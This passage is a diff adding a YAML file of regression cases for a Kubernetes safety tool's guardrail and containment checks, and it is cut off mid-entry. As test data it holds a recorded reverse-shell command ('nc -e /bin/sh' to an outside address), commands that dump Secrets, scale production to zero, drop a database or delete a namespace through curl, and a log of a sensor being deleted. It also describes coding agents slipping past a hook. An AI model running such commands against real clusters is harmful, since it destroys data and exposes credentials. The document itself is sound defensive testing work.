@@ -1,0 +1,2018 @@
+# Answers of released versions of kube-noob that were wrong, for `kube-noob withdrawn` (G685).
+#
+# `runs` are the commands of a case, over its `files`, `links`, `lines` and `stdin`. An answer is wrong where a run ends with 0,
+# and it is right where it ends with one of `right` (1 or 5 if not given). Where the exit code says nothing, what it
+# prints does: it is wrong where it fits `says`, and right where it fits `now`. `wrongIn` and `releases` are measured: scripts/withdrawn_versions.py --write
+# installs every release from PyPI and asks it. What no release got wrong has no place here.
+releases: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0,
+  0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0, 0.17.0]
+entries:
+- id: plan-pod-security
+  title: '`plan` said that a pod is replaced, and Pod Security refuses the new one'
+  look: Look for workloads with fewer pods than they ask for after a delete or a restart in a namespace that enforces
+    a level of Pod Security.
+  fixed: G631
+  wrongIn:
+    plan: [0.17.0]
+  runs:
+  - [plan, -f, cluster.yaml, --complete, kubectl delete pod web-7d9-0 -n shop]
+  files:
+    cluster.yaml: |
+      apiVersion: v1
+      kind: List
+      items:
+      - apiVersion: v1
+        kind: Namespace
+        metadata:
+          name: shop
+          labels:
+            kubernetes.io/metadata.name: shop
+            pod-security.kubernetes.io/enforce: restricted
+      - apiVersion: apps/v1
+        kind: Deployment
+        metadata:
+          name: web
+          namespace: shop
+          uid: d
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+          template:
+            metadata:
+              labels:
+                app: web
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+          updatedReplicas: 2
+      - apiVersion: apps/v1
+        kind: ReplicaSet
+        metadata:
+          name: web-7d9
+          namespace: shop
+          uid: r
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: Deployment
+            name: web
+            uid: d
+            controller: true
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+              pod-template-hash: 7d9
+          template:
+            metadata:
+              labels:
+                app: web
+                pod-template-hash: 7d9
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-0
+          namespace: shop
+          uid: p0
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n1
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-1
+          namespace: shop
+          uid: p1
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n2
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+- id: plan-quota
+  title: '`plan` said that a pod is replaced, and a quota refuses the new one'
+  look: Look for workloads with fewer pods than they ask for in a namespace whose ResourceQuota is used up.
+  fixed: G625
+  wrongIn:
+    plan: [0.17.0]
+  runs:
+  - [plan, -f, cluster.yaml, --complete, kubectl delete pod web-7d9-0 -n shop]
+  files:
+    cluster.yaml: |
+      apiVersion: v1
+      kind: List
+      items:
+      - apiVersion: v1
+        kind: Namespace
+        metadata:
+          name: shop
+          labels:
+            kubernetes.io/metadata.name: shop
+      - apiVersion: apps/v1
+        kind: Deployment
+        metadata:
+          name: web
+          namespace: shop
+          uid: d
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+          template:
+            metadata:
+              labels:
+                app: web
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+          updatedReplicas: 2
+      - apiVersion: apps/v1
+        kind: ReplicaSet
+        metadata:
+          name: web-7d9
+          namespace: shop
+          uid: r
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: Deployment
+            name: web
+            uid: d
+            controller: true
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+              pod-template-hash: 7d9
+          template:
+            metadata:
+              labels:
+                app: web
+                pod-template-hash: 7d9
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-0
+          namespace: shop
+          uid: p0
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n1
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-1
+          namespace: shop
+          uid: p1
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n2
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+      - apiVersion: v1
+        kind: ResourceQuota
+        metadata:
+          name: few
+          namespace: shop
+        spec:
+          hard:
+            pods: '1'
+        status:
+          hard:
+            pods: '1'
+          used:
+            pods: '2'
+- id: plan-drain
+  title: '`plan` allowed a drain that leaves pods without a node'
+  look: It said that room on the other nodes is not judged, and allowed the drain all the same. Look for pods that
+    are Pending.
+  fixed: G622
+  wrongIn:
+    plan: [0.17.0]
+  runs:
+  - [plan, -f, cluster.yaml, --complete, kubectl drain n1 --ignore-daemonsets]
+  files:
+    cluster.yaml: |
+      apiVersion: v1
+      kind: List
+      items:
+      - apiVersion: v1
+        kind: Namespace
+        metadata:
+          name: shop
+          labels:
+            kubernetes.io/metadata.name: shop
+      - apiVersion: apps/v1
+        kind: Deployment
+        metadata:
+          name: web
+          namespace: shop
+          uid: d
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+          template:
+            metadata:
+              labels:
+                app: web
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+          updatedReplicas: 2
+      - apiVersion: apps/v1
+        kind: ReplicaSet
+        metadata:
+          name: web-7d9
+          namespace: shop
+          uid: r
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: Deployment
+            name: web
+            uid: d
+            controller: true
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+              pod-template-hash: 7d9
+          template:
+            metadata:
+              labels:
+                app: web
+                pod-template-hash: 7d9
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-0
+          namespace: shop
+          uid: p0
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n1
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-1
+          namespace: shop
+          uid: p1
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n2
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+      - apiVersion: v1
+        kind: Node
+        metadata:
+          name: n1
+          labels:
+            kubernetes.io/hostname: n1
+        spec:
+          podCIDR: 10.0.0.0/24
+        status:
+          allocatable:
+            cpu: '4'
+            memory: 8Gi
+            pods: '110'
+          conditions:
+          - type: Ready
+            status: 'True'
+          nodeInfo:
+            kubeletVersion: v1.35.0
+      - apiVersion: v1
+        kind: Node
+        metadata:
+          name: n2
+          labels:
+            kubernetes.io/hostname: n2
+        spec:
+          podCIDR: 10.0.0.0/24
+        status:
+          allocatable:
+            cpu: '4'
+            memory: 8Gi
+            pods: '1'
+          conditions:
+          - type: Ready
+            status: 'True'
+          nodeInfo:
+            kubeletVersion: v1.35.0
+- id: plan-autoscaler
+  title: '`plan` allowed a number of replicas that an autoscaler sets back'
+  look: It named the autoscaler, and allowed the command. Look whether the workload has the number that was asked
+    for.
+  fixed: G626
+  wrongIn:
+    plan: [0.17.0]
+  runs:
+  - [plan, -f, cluster.yaml, --complete, kubectl scale deploy/web --replicas=6 -n shop]
+  files:
+    cluster.yaml: |
+      apiVersion: v1
+      kind: List
+      items:
+      - apiVersion: v1
+        kind: Namespace
+        metadata:
+          name: shop
+          labels:
+            kubernetes.io/metadata.name: shop
+      - apiVersion: apps/v1
+        kind: Deployment
+        metadata:
+          name: web
+          namespace: shop
+          uid: d
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+          template:
+            metadata:
+              labels:
+                app: web
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+          updatedReplicas: 2
+      - apiVersion: apps/v1
+        kind: ReplicaSet
+        metadata:
+          name: web-7d9
+          namespace: shop
+          uid: r
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: Deployment
+            name: web
+            uid: d
+            controller: true
+        spec:
+          replicas: 2
+          selector:
+            matchLabels:
+              app: web
+              pod-template-hash: 7d9
+          template:
+            metadata:
+              labels:
+                app: web
+                pod-template-hash: 7d9
+            spec:
+              containers:
+              - name: web
+                image: registry.example/web:1
+                resources:
+                  requests:
+                    cpu: 100m
+                    memory: 64Mi
+        status:
+          replicas: 2
+          readyReplicas: 2
+          availableReplicas: 2
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-0
+          namespace: shop
+          uid: p0
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n1
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+      - apiVersion: v1
+        kind: Pod
+        metadata:
+          name: web-7d9-1
+          namespace: shop
+          uid: p1
+          labels:
+            app: web
+            pod-template-hash: 7d9
+          ownerReferences:
+          - apiVersion: apps/v1
+            kind: ReplicaSet
+            name: web-7d9
+            uid: r
+            controller: true
+        spec:
+          containers:
+          - name: web
+            image: registry.example/web:1
+            resources:
+              requests:
+                cpu: 100m
+                memory: 64Mi
+          nodeName: n2
+        status:
+          phase: Running
+          conditions:
+          - type: Ready
+            status: 'True'
+      - apiVersion: autoscaling/v2
+        kind: HorizontalPodAutoscaler
+        metadata:
+          name: web
+          namespace: shop
+        spec:
+          minReplicas: 1
+          maxReplicas: 3
+          scaleTargetRef:
+            apiVersion: apps/v1
+            kind: Deployment
+            name: web
+          metrics:
+          - type: Resource
+            resource:
+              name: cpu
+              target:
+                type: Utilization
+                averageUtilization: 80
+        status:
+          currentReplicas: 2
+          desiredReplicas: 2
+- id: scale-to-zero
+  title: '`verify` allowed a command that stops every pod of a workload'
+  look: An agent's hook let `kubectl scale --replicas=0` and a patch to 0 through without a question. Look in the
+    audit log for workloads that were set to 0.
+  fixed: G601
+  wrongIn:
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0]
+  runs:
+  - [verify, --command, kubectl scale deploy/web --replicas=0 -n prod]
+- id: read-of-secrets
+  title: '`verify` allowed a command that prints the values of Secrets'
+  look: An agent could read them, and what it read is in its transcript. Change what was in them if the transcript
+    goes anywhere.
+  fixed: G602
+  wrongIn:
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0]
+  runs:
+  - [verify, --command, kubectl get secrets -A -o json]
+- id: hook-scale-to-zero
+  title: The hook for coding agents let a command through that stops every pod of a workload
+  look: The agent was not asked, and neither were you. Look in the audit log for workloads that its account set to
+    0.
+  fixed: G601
+  wrongIn:
+    hook claude-code: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0]
+  runs:
+  - [hook, claude-code]
+  says: \A\s*\Z
+  now: '"ask"'
+  stdin: |
+    {"hook_event_name": "PreToolUse", "tool_name": "Bash", "tool_input": {"command": "kubectl scale deploy/web --replicas=0 -n prod"}, "cwd": "/tmp"}
+- id: hook-read-of-secrets
+  title: The hook for coding agents let a command through that prints the values of Secrets
+  look: What the agent read is in its transcript. Change what was in them if the transcript goes anywhere.
+  fixed: G602
+  wrongIn:
+    hook claude-code: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0]
+  runs:
+  - [hook, claude-code]
+  says: \A\s*\Z
+  now: '"ask"'
+  stdin: |
+    {"hook_event_name": "PreToolUse", "tool_name": "Bash", "tool_input": {"command": "kubectl get secrets -A -o json"}, "cwd": "/tmp"}
+- id: reverse-shell-in-the-events
+  title: '`posture contain` said contained while a sensor had seen a reverse shell in the pod'
+  look: 'Falco events below Warning were listed and not judged: `nc -e /bin/sh`, `nsenter`, `mount`, `modprobe`, and
+    a download that is run. Ask again with the same evidence, and take such an event for a break-in until you know
+    better.'
+  fixed: G571
+  wrongIn:
+    posture contain: [0.14.0, 0.15.0]
+  runs:
+  - [posture, contain, -f, m.yaml, --profile, p.yaml, --sensor-events, events.json, --collected-at, '2026-12-08T10:00:00Z']
+  files:
+    m.yaml: |
+      apiVersion: apps/v1
+      kind: Deployment
+      metadata:
+        name: web
+        namespace: shop
+      spec:
+        selector:
+          matchLabels:
+            app: web
+        template:
+          metadata:
+            labels:
+              app: web
+          spec:
+            automountServiceAccountToken: false
+            containers:
+            - image: example.invalid/app@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+              name: a
+              securityContext:
+                allowPrivilegeEscalation: false
+                capabilities:
+                  drop:
+                  - ALL
+                runAsNonRoot: true
+                seccompProfile:
+                  type: RuntimeDefault
+      ---
+      apiVersion: v1
+      kind: ServiceAccount
+      metadata:
+        name: default
+        namespace: shop
+      ---
+      apiVersion: networking.k8s.io/v1
+      kind: NetworkPolicy
+      metadata:
+        name: deny
+        namespace: shop
+      spec:
+        podSelector: {}
+        policyTypes:
+        - Egress
+      ---
+      apiVersion: v1
+      kind: Node
+      metadata:
+        name: n1
+      status:
+        addresses:
+        - address: 10.0.1.5
+          type: InternalIP
+      ---
+      apiVersion: v1
+      kind: Endpoints
+      metadata:
+        name: kubernetes
+        namespace: default
+      subsets:
+      - addresses:
+        - ip: 10.0.0.1
+        ports:
+        - port: 6443
+    p.yaml: |
+      apiVersion: kube-noob.dev/v1alpha1
+      kind: ContainmentProfile
+      metadata:
+        name: all
+      spec:
+        acceptedAssumptions:
+        - admission-mutation-preserves-containment
+        - admission-sets-restricted-defaults
+        - cluster-dns-is-not-a-relay
+        - cni-enforces-networkpolicy
+        - devices-do-not-reach-the-node
+        - mounted-secrets-hold-no-api-credentials
+        - rbac-input-complete
+        - websocket-upgrade-needs-create
+        - workload-input-complete
+    events.json: |
+      {"rule": "Falco internal: metrics snapshot", "priority": "Informational", "source": "internal", "hostname": "falco-x7k2q", "time": "2026-12-08T09:59:00.000000000Z", "output_fields": {"evt.hostname": "falco-x7k2q", "scap.n_evts": 91234, "scap.n_drops": 0, "scap.n_drops_prev": 0, "scap.n_drops_perc": 0.0, "scap.evts_drop_rate_sec": 0.0, "falco.outputs_queue_num_drops": 0}}
+      {"output": "Notice ops: nc", "priority": "Notice", "rule": "ops: nc", "source": "syscall", "time": "2026-12-08T11:00:00.000000000Z", "hostname": "falco-x7k2q", "output_fields": {"k8s.ns.name": "shop", "k8s.pod.name": "web-5d8f-x7k2q", "container.id": "abc123", "proc.cmdline": "nc -e /bin/sh 203.0.113.5 4444", "evt.type": "execve", "proc.tty": 0, "proc.name": "nc", "proc.exepath": "/usr/bin/nc"}}
+      {"rule": "Falco internal: metrics snapshot", "priority": "Informational", "source": "internal", "hostname": "falco-x7k2q", "time": "2026-12-08T12:00:30.000000000Z", "output_fields": {"evt.hostname": "falco-x7k2q", "scap.n_evts": 191234, "scap.n_drops": 0, "scap.n_drops_prev": 0, "scap.n_drops_perc": 0.0, "scap.evts_drop_rate_sec": 0.0, "falco.outputs_queue_num_drops": 0}}
+- id: account-used-from-elsewhere
+  title: '`posture contain` said contained while the audit log showed the pod''s account in use from another place'
+  look: The report said that where the token was used is not compared. Ask again with the same audit log, and see
+    `kube-noob posture tokens`.
+  fixed: G549
+  wrongIn:
+    posture contain: [0.14.0, 0.15.0]
+  runs:
+  - [posture, contain, -f, m.yaml, --profile, p.yaml, --audit-log, audit.log, --audit-policy, policy.yaml, --collected-at,
+    '2026-12-08T10:00:00Z']
+  lines:
+    audit.log:
+      from: '2026-12-08T09:50:00+00:00'
+      every: 10
+      count: 360
+      line: '{"kind": "Event", "apiVersion": "audit.k8s.io/v1", "level": "Metadata", "auditID": "{at}", "stage": "ResponseComplete",
+        "verb": "update", "user": {"username": "system:node:n1", "groups": ["system:nodes"]}, "sourceIPs": ["192.168.0.11"],
+        "objectRef": {"resource": "leases", "namespace": "kube-node-lease", "name": "n1"}, "responseStatus": {"code":
+        200}, "requestReceivedTimestamp": "{at}", "stageTimestamp": "{at}"}'
+      then: '2026-12-08T10:06:00.500000Z'
+      last: '{"kind": "Event", "apiVersion": "audit.k8s.io/v1", "level": "Metadata", "auditID": "elsewhere", "stage":
+        "ResponseComplete", "verb": "get", "user": {"username": "system:serviceaccount:shop:default", "uid": "u",
+        "groups": ["system:serviceaccounts", "system:serviceaccounts:shop", "system:authenticated"]}, "sourceIPs":
+        ["203.0.113.9"], "objectRef": {"resource": "configmaps", "namespace": "shop", "name": "x", "apiVersion": "v1"},
+        "responseStatus": {"code": 200}, "requestReceivedTimestamp": "2026-12-08T10:06:00.500000Z", "stageTimestamp":
+        "2026-12-08T10:06:00.500000Z"}'
+  files:
+    m.yaml: |
+      # The runtime bundle (G511): a Pod exported from a cluster with its status (its own address and its node's), a
+      # ServiceAccount that may read one ConfigMap, and egress denied. On its own it is contained (exit 0). evidence/ is
+      # what happened while it ran -- an audit log, a Falco alert, a CloudTrail role exchange and the audit policy that
+      # wrote the log -- and `--evidence evidence` takes the verdict away (exit 5): evidence only ever takes a verdict
+      # away; a log, a sensor or a trail that shows nothing never gives one.
+      # Read it with: --cloud-cluster oidc.eks.eu-west-1.amazonaws.com/id/0A1B2C3D4E5F60718293A4B5C6D7E8F9
+      #   --collected-at 2026-12-08T10:00:00Z
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: web
+        namespace: shop
+        uid: 3c5e2b1a-0000-4000-8000-000000000001
+        labels:
+          app: web
+      spec:
+        automountServiceAccountToken: true
+        containers:
+          - name: app
+            image: example.invalid/app@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+            securityContext:
+              allowPrivilegeEscalation: false
+              runAsNonRoot: true
+              capabilities:
+                drop: ["ALL"]
+              seccompProfile:
+                type: RuntimeDefault
+      status:
+        podIP: 10.244.1.7
+        podIPs:
+          - ip: 10.244.1.7
+        hostIP: 192.168.0.11
+        hostIPs:
+          - ip: 192.168.0.11
+      ---
+      apiVersion: v1
+      kind: ServiceAccount
+      metadata:
+        name: default
+        namespace: shop
+      ---
+      apiVersion: rbac.authorization.k8s.io/v1
+      kind: Role
+      metadata:
+        name: web-reader
+        namespace: shop
+      rules:
+        - apiGroups: [""]
+          resources: ["configmaps"]
+          verbs: ["get"]
+      ---
+      apiVersion: rbac.authorization.k8s.io/v1
+      kind: RoleBinding
+      metadata:
+        name: web-reader
+        namespace: shop
+      roleRef:
+        apiGroup: rbac.authorization.k8s.io
+        kind: Role
+        name: web-reader
+      subjects:
+        - kind: ServiceAccount
+          name: default
+          namespace: shop
+      ---
+      apiVersion: networking.k8s.io/v1
+      kind: NetworkPolicy
+      metadata:
+        name: deny-egress
+        namespace: shop
+      spec:
+        podSelector: {}
+        policyTypes: ["Egress"]
+      ---
+      apiVersion: v1
+      kind: Node
+      metadata:
+        name: n1
+      status:
+        addresses:
+          - type: InternalIP
+            address: 192.168.0.11
+      ---
+      apiVersion: v1
+      kind: Endpoints
+      metadata:
+        name: kubernetes
+        namespace: default
+      subsets:
+        - addresses:
+            - ip: 10.0.0.1
+          ports:
+            - port: 6443
+    p.yaml: |
+      # Every assumption posture contain knows, accepted: what is left undetermined is the input's, not the profile's.
+      apiVersion: kube-noob.dev/v1alpha1
+      kind: ContainmentProfile
+      spec:
+        acceptedAssumptions:
+          - admission-mutation-preserves-containment
+          - admission-sets-restricted-defaults
+          - cluster-dns-is-not-a-relay
+          - cni-enforces-networkpolicy
+          - devices-do-not-reach-the-node
+          - mounted-secrets-hold-no-api-credentials
+          - rbac-input-complete
+          - websocket-upgrade-needs-create
+          - workload-input-complete
+    policy.yaml: |
+      apiVersion: audit.k8s.io/v1
+      kind: Policy
+      rules:
+      - level: Metadata
+- id: sensor-deleted
+  title: '`posture contain` said contained while the audit log showed that the sensor had been deleted'
+  look: What the sensor did not see after that was read as nothing to see. Ask again with the same audit log.
+  fixed: G544
+  wrongIn:
+    posture contain: [0.14.0, 0.15.0]
+  runs:
+  - [posture, contain, -f, m.yaml, --profile, p.yaml, --audit-log, audit.log, --audit-policy, policy.yaml, --collected-at,
+    '2026-12-08T10:00:00Z']
+  lines:
+    audit.log:
+      from: '2026-12-08T09:50:00+00:00'
+      every: 10
+      count: 360
+      line: '{"kind": "Event", "apiVersion": "audit.k8s.io/v1", "level": "Metadata", "auditID": "{at}", "stage": "ResponseComplete",
+        "verb": "update", "user": {"username": "system:node:n1", "groups": ["system:nodes"]}, "sourceIPs": ["192.168.0.11"],
+        "objectRef": {"resource": "leases", "namespace": "kube-node-lease", "name": "n1"}, "responseStatus": {"code":
+        200}, "requestReceivedTimestamp": "{at}", "stageTimestamp": "{at}"}'
+      then: '2026-12-08T10:06:00.500000Z'
+      last: '{"kind": "Event", "apiVersion": "audit.k8s.io/v1", "level": "Metadata", "auditID": "deleted", "stage":
+        "ResponseComplete", "verb": "delete", "user": {"username": "mallory"}, "sourceIPs": ["203.0.113.9"], "objectRef":
+        {"resource": "daemonsets", "name": "falco", "namespace": "falco", "apiGroup": "apps", "apiVersion": "v1"},
+        "responseStatus": {"code": 200}, "requestReceivedTimestamp": "2026-12-08T10:06:00.500000Z", "stageTimestamp":
+        "2026-12-08T10:06:00.500000Z"}'
+  files:
+    m.yaml: |
+      # The runtime bundle (G511): a Pod exported from a cluster with its status (its own address and its node's), a
+      # ServiceAccount that may read one ConfigMap, and egress denied. On its own it is contained (exit 0). evidence/ is
+      # what happened while it ran -- an audit log, a Falco alert, a CloudTrail role exchange and the audit policy that
+      # wrote the log -- and `--evidence evidence` takes the verdict away (exit 5): evidence only ever takes a verdict
+      # away; a log, a sensor or a trail that shows nothing never gives one.
+      # Read it with: --cloud-cluster oidc.eks.eu-west-1.amazonaws.com/id/0A1B2C3D4E5F60718293A4B5C6D7E8F9
+      #   --collected-at 2026-12-08T10:00:00Z
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: web
+        namespace: shop
+        uid: 3c5e2b1a-0000-4000-8000-000000000001
+        labels:
+          app: web
+      spec:
+        automountServiceAccountToken: true
+        containers:
+          - name: app
+            image: example.invalid/app@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+            securityContext:
+              allowPrivilegeEscalation: false
+              runAsNonRoot: true
+              capabilities:
+                drop: ["ALL"]
+              seccompProfile:
+                type: RuntimeDefault
+      status:
+        podIP: 10.244.1.7
+        podIPs:
+          - ip: 10.244.1.7
+        hostIP: 192.168.0.11
+        hostIPs:
+          - ip: 192.168.0.11
+      ---
+      apiVersion: v1
+      kind: ServiceAccount
+      metadata:
+        name: default
+        namespace: shop
+      ---
+      apiVersion: rbac.authorization.k8s.io/v1
+      kind: Role
+      metadata:
+        name: web-reader
+        namespace: shop
+      rules:
+        - apiGroups: [""]
+          resources: ["configmaps"]
+          verbs: ["get"]
+      ---
+      apiVersion: rbac.authorization.k8s.io/v1
+      kind: RoleBinding
+      metadata:
+        name: web-reader
+        namespace: shop
+      roleRef:
+        apiGroup: rbac.authorization.k8s.io
+        kind: Role
+        name: web-reader
+      subjects:
+        - kind: ServiceAccount
+          name: default
+          namespace: shop
+      ---
+      apiVersion: networking.k8s.io/v1
+      kind: NetworkPolicy
+      metadata:
+        name: deny-egress
+        namespace: shop
+      spec:
+        podSelector: {}
+        policyTypes: ["Egress"]
+      ---
+      apiVersion: v1
+      kind: Node
+      metadata:
+        name: n1
+      status:
+        addresses:
+          - type: InternalIP
+            address: 192.168.0.11
+      ---
+      apiVersion: v1
+      kind: Endpoints
+      metadata:
+        name: kubernetes
+        namespace: default
+      subsets:
+        - addresses:
+            - ip: 10.0.0.1
+          ports:
+            - port: 6443
+    p.yaml: |
+      # Every assumption posture contain knows, accepted: what is left undetermined is the input's, not the profile's.
+      apiVersion: kube-noob.dev/v1alpha1
+      kind: ContainmentProfile
+      spec:
+        acceptedAssumptions:
+          - admission-mutation-preserves-containment
+          - admission-sets-restricted-defaults
+          - cluster-dns-is-not-a-relay
+          - cni-enforces-networkpolicy
+          - devices-do-not-reach-the-node
+          - mounted-secrets-hold-no-api-credentials
+          - rbac-input-complete
+          - websocket-upgrade-needs-create
+          - workload-input-complete
+    policy.yaml: |
+      apiVersion: audit.k8s.io/v1
+      kind: Policy
+      rules:
+      - level: Metadata
+- id: kubectx
+  title: '`verify` allowed `kubectx`, which sends the next commands to another cluster'
+  look: Look whether commands that an agent ran after a `kubectx` went to another cluster than was meant. `kubectl
+    config use-context`, which is the same, was asked about.
+  fixed: G603
+  wrongIn:
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0]
+  runs:
+  - [verify, --command, kubectx prod]
+- id: drop-database
+  title: '`verify` said allow to a command that it knows nothing of, such as one that deletes a database'
+  look: 'Do not go by an `allow` for a line without a Kubernetes command: nothing in it was looked at. The word is
+    `not-checked` now, and known commands that destroy data ask.'
+  fixed: G604
+  wrongIn:
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0]
+  runs:
+  - [verify, --command, psql -c 'DROP DATABASE app']
+- id: label-removed
+  title: '`verify` allowed a command that takes a pod out of its Service'
+  look: Look for Services without a ready endpoint where a label was taken from a pod, or changed with `--overwrite`.
+  fixed: G606
+  wrongIn:
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0, 0.16.0]
+  runs:
+  - [verify, --command, kubectl label pod web-1 app-]
+- id: curl-delete
+  title: '`verify` allowed a request that deletes a namespace with curl'
+  look: 'Look in the audit log for requests of curl and wget that changed or deleted something: they were no Kubernetes
+    command to it.'
+  fixed: G561
+  wrongIn:
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0, 0.13.0, 0.14.0, 0.15.0]
+  runs:
+  - [verify, --command, 'curl -k -X DELETE https://10.0.0.1:6443/api/v1/namespaces/prod']
+- id: outside-the-baseline
+  title: A Pod outside the Pod Security baseline had no finding (SELinux type, AppArmor, sysctls)
+  look: Audit again whatever sets `seLinuxOptions.type`, an `Unconfined` AppArmor profile, a sysctl or `hostProcess`.
+  fixed: G599
+  wrongIn:
